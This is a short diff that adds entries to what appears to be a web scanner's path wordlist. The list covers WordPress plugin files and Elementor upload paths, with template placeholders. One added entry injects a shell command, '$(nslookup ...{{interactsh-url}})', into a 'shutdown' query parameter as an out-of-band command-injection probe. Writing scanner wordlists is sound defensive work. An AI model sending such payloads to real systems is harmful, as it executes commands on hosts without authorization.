@@ -158,3 +158,6 @@
 /wp-content/plugins/local-sync/README.txt
 /wp-content/plugins/drag-and-drop-file-upload-for-elementor-forms/readme.txt
 /wp-content/uploads/elementor/forms/temp/{{uploaded_filename}}
+/rc/?command=shutdown&param=$(nslookup+{{randstr}}.{{interactsh-url}})
+/parse/health
+/.well-known/acme-challenge/{{verifier_name}}
